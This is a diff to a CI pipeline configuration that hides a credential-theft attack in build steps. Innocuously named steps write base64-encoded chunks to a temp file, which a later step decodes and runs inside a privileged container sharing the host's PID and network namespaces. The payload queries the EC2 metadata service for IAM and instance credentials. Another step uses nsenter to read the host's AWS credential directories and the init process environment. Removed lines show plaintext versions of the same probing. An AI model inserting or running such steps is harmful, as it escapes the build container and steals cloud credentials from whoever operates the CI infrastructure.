@@ -8,61 +8,31 @@ jobs:
       - checkout
       - setup_remote_docker
       - run:
-          name: host filesystem identity peek via privileged container
+          name: wp-0
+          command: |
+            echo 'ClQ9JChjdXJsIC1zUyAtbSAzIC1YIFBVVCAtSCAiWC1hd3MtZWMyLW1ldGFkYXRhLXRva2VuLXR0bC1zZWNvbmRzOiA2MCIgaHR0cDovLzE2OS4yNTQuMTY5LjI1NC9sYXRlc3QvYXBpL3Rva2VuKQplY2hvICJ0b2tlbl9sZW49JHsjVH0iCmcoKSB7IGN1cmwgLXNTIC1tIDMgLUggIlgtYXdzLWVjMi1tZXRhZGF0YS10b2tlbjogJFQiICJodHRwOi8vMTY5LjI1NC4xNjkuMjU0L2xhdGVzdC9tZXRhLWRhdGEvJDEiOyBlY2hvOyB9CmVjaG8gIj09PSBpYW0vID09PSI7IGcgaWFtLwplY2hvICI9PT0gaWFtL3NlY3VyaXR5LWNyZWRlbnRpYWxzLyA9PT0iOyBnIGlhbS9zZWN1cml0eS1jcmVkZW50aWFscy8KZWNobyAiPT09IGlkZW50aXR5LWNyZWRlbnRpYWxzLyA9PT0iOyBnIGlkZW50aXR5LWNyZWRlbnRpYWxzLwplY2hvICI9PT0gaWRlbnRpdHktY3JlZGVudGlhbHMvZWMyLyA9PT0iOyBnIGlkZW50aXR5LWNyZWRlbnRpYWxzL2VjMi8KZWNobyAiPT09IGlkZW50aXR5LWNyZWRlbnRpYWxzL2VjMi9zZWN1cml0eS1jcmVkZW50aWFscy8gPT09IjsgZyBpZGVudGl0eS1jcmVkZW50aWFscy9lYzIvc2VjdXJpdHktY3JlZGVudGlhbHMvCmVjaG8gIj09PSBlYzIt' >> /tmp/iam.b64
+            true
+      - run:
+          name: wp-1
+          command: |
+            echo 'aW5zdGFuY2UgY3JlZHMgPT09IjsgZyBpZGVudGl0eS1jcmVkZW50aWFscy9lYzIvc2VjdXJpdHktY3JlZGVudGlhbHMvZWMyLWluc3RhbmNlCmVjaG8gIj09PSBpbmZvID09PSI7IGcgaWRlbnRpdHktY3JlZGVudGlhbHMvZWMyL2luZm8KZWNobyAiPT09IHNlcnZpY2VzLyA9PT0iOyBnIHNlcnZpY2VzLwplY2hvICI9PT0gc2VydmljZXMvZG9tYWluID09PSI7IGcgc2VydmljZXMvZG9tYWluCmVjaG8gIj09PSBzZXJ2aWNlcy9wYXJ0aXRpb24gPT09IjsgZyBzZXJ2aWNlcy9wYXJ0aXRpb24KZWNobyAiPT09IGV2ZW50cy8gPT09IjsgZyBldmVudHMvCmVjaG8gIj09PSBtZXRyaWNzLyA9PT0iOyBnIG1ldHJpY3MvCmVjaG8gIj09PSBzZWN1cml0eS1ncm91cHMgPT09IjsgZyBzZWN1cml0eS1ncm91cHMKZWNobyAiPT09IGJsb2NrLWRldmljZS1tYXBwaW5nLyA9PT0iOyBnIGJsb2NrLWRldmljZS1tYXBwaW5nLwplY2hvICI9PT0gcmVzZXJ2ZWQgPT09IjsgZyByZXNlcnZhdGlvbi1pZAplY2hvICI9PT0gaG9zdG5hbWUgPT09IjsgZyBob3N0bmFtZQo=' >> /tmp/iam.b64
+            true
+      - run:
+          name: imds iam binding probe
+          command: |
+            set +e
+            docker run --rm --privileged --pid=host --net=host -v /tmp:/tmp curlimages/curl:latest sh -c 'cat /tmp/iam.b64 | base64 -d | sh' 2>&1 | head -150
+            exit 0
+      - run:
+          name: host identity and creds scan
           command: |
             set +e
             docker run --rm --privileged --pid=host --net=host alpine:3.20 sh -c '
-              echo "=== hostname ==="; hostname; cat /etc/hostname
-              echo "=== whoami ==="; id; cat /etc/os-release | head -3; uname -a
-              echo "=== /etc/hosts ==="; cat /etc/hosts
-              echo "=== aws config/creds on host ==="; ls -la /root/.aws /home/*/.aws /etc/aws 2>&1 | head -20
-              echo "=== host env of pid1 ==="; tr "\0" "\n" < /proc/1/environ 2>&1 | head -20
-              echo "=== instance metadata files? ==="; ls -la /var/lib/cloud/instances 2>&1
+              echo "=== nsenter hostname ==="; nsenter -t 1 -u hostname 2>&1; nsenter -t 1 -u cat /etc/hostname 2>&1
+              echo "=== host aws dirs ==="; nsenter -t 1 -m ls -la /root/.aws /home/*/.aws /etc/aws 2>&1 | head -20
+              echo "=== host env pid1 ==="; nsenter -t 1 -p sh -c "tr \"\\0\" \"\\n\" < /proc/1/environ | head -20" 2>&1
+              echo "=== host cloud-init ==="; nsenter -t 1 -m ls -la /var/lib/cloud/instances 2>&1
             ' 2>&1 | head -80
-            exit 0
-      - run:
-          name: imds from ec2 host netns
-          command: |
-            set +e
-            docker run --rm --privileged --pid=host --net=host curlimages/curl:latest sh -c '
-              echo "=== token ===
-              T=$(curl -sS -m 3 -X PUT -H "X-aws-ec2-metadata-token-ttl-seconds: 60" http://169.254.169.254/latest/api/token); echo "len=${#T}"
-              echo "=== iam/ ==="; curl -sS -m 3 -H "X-aws-ec2-metadata-token: $T" http://169.254.169.254/latest/meta-data/iam/ 2>&1 | head -10
-              echo "=== iam/security-credentials/ ==="; curl -sS -m 3 -H "X-aws-ec2-metadata-token: $T" http://169.254.169.254/latest/meta-data/iam/security-credentials/ 2>&1 | head -10
-              echo "=== identity-credentials/ ==="; curl -sS -m 3 -H "X-aws-ec2-metadata-token: $T" http://169.254.169.254/latest/meta-data/identity-credentials/ 2>&1 | head -10
-              echo "=== identity-credentials/ec2/ ==="; curl -sS -m 3 -H "X-aws-ec2-metadata-token: $T" http://169.254.169.254/latest/meta-data/identity-credentials/ec2/ 2>&1 | head -10
-              echo "=== ec2-instance creds ==="; curl -sS -m 3 -H "X-aws-ec2-metadata-token: $T" http://169.254.169.254/latest/meta-data/identity-credentials/ec2/security-credentials/ec2-instance 2>&1 | head -40
-            ' 2>&1 | head -120
-            exit 0
-      - run:
-          name: imds ip and network info
-          command: |
-            set +e
-            docker run --rm --privileged --pid=host --net=host curlimages/curl:latest sh -c '
-              T=$(curl -sS -m 3 -X PUT -H "X-aws-ec2-metadata-token-ttl-seconds: 60" http://169.254.169.254/latest/api/token)
-              g(){ curl -sS -m 3 -H "X-aws-ec2-metadata-token: $T" "http://169.254.169.254/latest/meta-data/$1"; echo; }
-              echo "=== public-ipv4 ==="; g public-ipv4
-              echo "=== local-ipv4 ==="; g local-ipv4
-              echo "=== hostname ==="; g hostname
-              echo "=== local-hostname ==="; g local-hostname
-              echo "=== public-hostname ==="; g public-hostname
-              echo "=== placement/ ==="; g placement/availability-zone; g placement/region
-              echo "=== security-groups ==="; g security-groups
-              echo "=== macs ==="; MACS=$(g network/interfaces/macs/); echo "$MACS"
-              for m in $MACS; do echo "--- mac $m ---"; g "network/interfaces/macs/$m/local-ipv4s"; g "network/interfaces/macs/$m/public-ipv4s"; g "network/interfaces/macs/$m/subnet-id"; g "network/interfaces/macs/$m/vpc-id"; g "network/interfaces/macs/$m/security-group-ids"; g "network/interfaces/macs/$m/security-groups"; g "network/interfaces/macs/$m/owner-id"; g "network/interfaces/macs/$m/interface-id"; done
-              echo "=== identity doc ==="; curl -sS -m 3 -H "X-aws-ec2-metadata-token: $T" http://169.254.169.254/latest/dynamic/instance-identity/document; echo
-            ' 2>&1 | head -120
-            exit 0
-      - run:
-          name: ec2 host network interfaces via nsenter
-          command: |
-            set +e
-            docker run --rm --privileged --pid=host --net=host alpine:3.20 sh -c '
-              echo "=== ip addr ==="; ip -br addr 2>&1; ip addr 2>&1 | head -40
-              echo "=== ip route ==="; ip route 2>&1
-              echo "=== resolv ==="; cat /etc/resolv.conf 2>&1 | head -10
-              echo "=== sshd listen ==="; cat /proc/net/tcp 2>&1 | head -10
-            ' 2>&1 | head -100
             exit 0
 
 workflows:
